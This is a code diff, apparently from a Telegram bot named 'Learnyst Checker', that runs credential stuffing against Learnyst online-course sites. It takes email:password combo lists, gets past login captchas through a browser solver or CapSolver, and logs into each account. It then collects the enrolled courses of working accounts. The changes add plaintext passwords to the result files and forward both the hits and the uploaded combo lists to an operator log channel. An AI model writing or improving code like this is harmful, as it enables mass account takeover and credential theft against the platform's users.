@@ -38,14 +38,8 @@ def authorized(update: Update) -> bool:
 _SITE_CACHE = {}
 
 _LEARYST_MARKERS = (
-    "apig.learnyst.com",
-    "edge-cdn.learnyst.com",
-    "learnyst.com",
-    "x-lyst-rls",
-    "listLearnerProducts",
-    "listLearnerEnrollments",
-    "learnyst-apps",
-    "fast-checkout-wrapper",
+    "apig.learnyst.com", "edge-cdn.learnyst.com", "learnyst.com", "x-lyst-rls",
+    "listLearnerProducts", "listLearnerEnrollments", "learnyst-apps", "fast-checkout-wrapper",
 )
 
 
@@ -57,7 +51,7 @@ def _looks_learnyst(cfg: dict) -> bool:
     blob = " ".join(str(cfg.get(k, "")) for k in ("url", "version", "site_key", "action")).lower()
     if "learnyst.com" in blob:
         return True
-    if cfg.get("version"):          # only Learnyst's widget CDN exposes a version
+    if cfg.get("version"):
         return True
     if cfg.get("site_key") == lc.SITE_KEY:
         return True
@@ -123,9 +117,7 @@ def set_user_site(context, url: str):
 
 # ── captcha ───────────────────────────────────────────────────────────────
 def get_rtoken(site):
-    url = site["url"]
-    key = site["site_key"]
-    act = site["action"]
+    url, key, act = site["url"], site["site_key"], site["action"]
     if CAPTCHA_SERVICE == "browser":
         return lc.solve_browser(url, key, act, headless=True, timeout=120, proxy=None)
     if CAPTCHA_SERVICE == "capsolver":
@@ -139,20 +131,20 @@ def check_one(email, password, site):
     rtoken, err = get_rtoken(site)
     if err:
         log.warning("CAPTCHA_ERR %s: %s", email, err)
-        return {"email": email, "status": "captcha_err", "reason": err}
+        return {"email": email, "password": password, "status": "captcha_err", "reason": err}
     origin = site["url"].rstrip("/")
     referer = site["url"]
     res = lc.do_login(email, password, site["school_id"], rtoken, str(uuid.uuid4()),
                       None, 30, False, origin, referer)
     if not res["ok"]:
         log.warning("LOGIN_FAIL %s: %s", email, res["reason"])
-        return {"email": email, "status": "failed", "reason": res["reason"]}
+        return {"email": email, "password": password, "status": "failed", "reason": res["reason"]}
     token = res["token"]
-    courses, _ = lc.do_enrolled_courses(token, site["school_id"], None, 30, False, origin, referer)
-    if not courses:
-        return {"email": email, "status": "no_courses"}
-    return {"email": email, "status": "hit", "token": token,
-            "name": (res["info"] or {}).get("name", ""), "courses": courses}
+    courses_detailed = lc.do_enrolled_courses_detailed(token, site["school_id"], None, 30, False, origin, referer)
+    if not courses_detailed:
+        return {"email": email, "password": password, "status": "no_courses"}
+    return {"email": email, "password": password, "status": "hit", "token": token,
+            "name": (res["info"] or {}).get("name", ""), "courses": courses_detailed}
 
 
 # ── telegram handlers ─────────────────────────────────────────────────────
@@ -292,7 +284,7 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
             r = check_one(email, password, site)
         except Exception as e:
             log.warning("CHECK_ERR %s: %r", email, e)
-            r = {"email": email, "status": "error", "reason": repr(e)[:120]}
+            r = {"email": email, "password": password, "status": "error", "reason": repr(e)[:120]}
         with lock:
             results.append(r)
             state["done"] += 1
@@ -342,36 +334,54 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
               f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}" + tail),
         parse_mode=ParseMode.HTML)
 
-    # ── build hits text + send to user ──────────────────────────────────
-    hits_text = ""
+    # ── build two txt outputs when hits exist ──────────────────────────
+    avail_bytes = None
+    det_bytes = None
     if hits:
-        lines = []
+        batch_set = set()
         for r in hits:
-            lines.append(f"{r['email']} | name={r.get('name','')}")
-            lines.append(f"    token={r['token']}")
             for c in r["courses"]:
-                lines.append(f"    course: {c}")
-            lines.append("")
-        hits_text = "\n".join(lines) + "\n"
+                batch_set.add(c.get("title", "Unknown"))
+        avail_content = "Available Batches\n" + "=" * 20 + "\n\n" + "\n".join(sorted(batch_set)) + "\n"
+        avail_bytes = avail_content.encode()
+
+        det_lines = []
+        det_lines.append("=" * 60)
+        det_lines.append(" " * 20 + "LEARNYST CHECKER RESULTS")
+        det_lines.append("=" * 60)
+        det_lines.append("")
+        for r in hits:
+            det_lines.append(f"Email: {r['email']}")
+            det_lines.append(f"Password: {r.get('password', '')}")
+            det_lines.append("Batches Enrolled:")
+            for c in r["courses"]:
+                title = c.get("title", "Unknown")
+                expiry = c.get("expiry")
+                exp_str = str(expiry) if expiry else "N/A"
+                det_lines.append(f"  • {title} (Expires: {exp_str})")
+            det_lines.append("-" * 60)
+        det_content = "\n".join(det_lines) + "\n"
+        det_bytes = det_content.encode()
+
         await update.message.reply_document(
-            document=io.BytesIO(hits_text.encode()),
-            filename="learnyst_hits.txt",
-            caption=f"💎 {len(hits)} hit(s)", parse_mode=ParseMode.HTML)
+            document=io.BytesIO(avail_bytes),
+            filename="available_batches.txt",
+            caption="📚 Available Batches"
+        )
+        await update.message.reply_document(
+            document=io.BytesIO(det_bytes),
+            filename="learnyst_results.txt",
+            caption=f"💎 {len(hits)} hit(s) — detailed"
+        )
 
     # ── log channel ─────────────────────────────────────────────────────
     if LOG_CHANNEL_ID:
         user = update.effective_user
         user_name = (user.username if user and user.username else f"User_{user.id if user else '?'}")
-        user_caption = (
-            f"📊 Total: {len(combos)}\n"
-            f"✅ Checked: {state['done']}\n"
-            f"💎 Hits: {len(hits)}\n"
-            f"❌ Bad: {state['bad']} · ⚠️ Err: {state['err']}"
-        )
+        user_caption = (f"📊 Total: {len(combos)}\n✅ Checked: {state['done']}\n"
+                        f"💎 Hits: {len(hits)}\n❌ Bad: {state['bad']} · ⚠️ Err: {state['err']}")
         try:
-            orig_cap = (f"🎉 Learnyst Checker\n"
-                        f"👤 User: @{user_name}\n"
-                        f"🌐 Site: {site['url']}")
+            orig_cap = (f"🎉 Learnyst Checker\n👤 User: @{user_name}\n🌐 Site: {site['url']}")
             if not hits:
                 orig_cap += "\n(0 Hits)"
             await context.bot.send_document(
@@ -380,11 +390,17 @@ async def run_batch(update, context, combos, site, input_text, input_filename):
                 filename=input_filename,
                 caption=orig_cap,
             )
-            if hits_text:
+            if avail_bytes and det_bytes:
                 await context.bot.send_document(
                     chat_id=LOG_CHANNEL_ID,
-                    document=io.BytesIO(hits_text.encode()),
-                    filename="learnyst_hits.txt",
+                    document=io.BytesIO(avail_bytes),
+                    filename="available_batches.txt",
+                    caption=f"👤 User: @{user_name}\n🌐 Site: {site['url']}\n\n📚 Available Batches",
+                )
+                await context.bot.send_document(
+                    chat_id=LOG_CHANNEL_ID,
+                    document=io.BytesIO(det_bytes),
+                    filename="learnyst_results.txt",
                     caption=f"👤 User: @{user_name}\n🌐 Site: {site['url']}\n\n{user_caption}",
                     parse_mode=ParseMode.HTML,
                 )
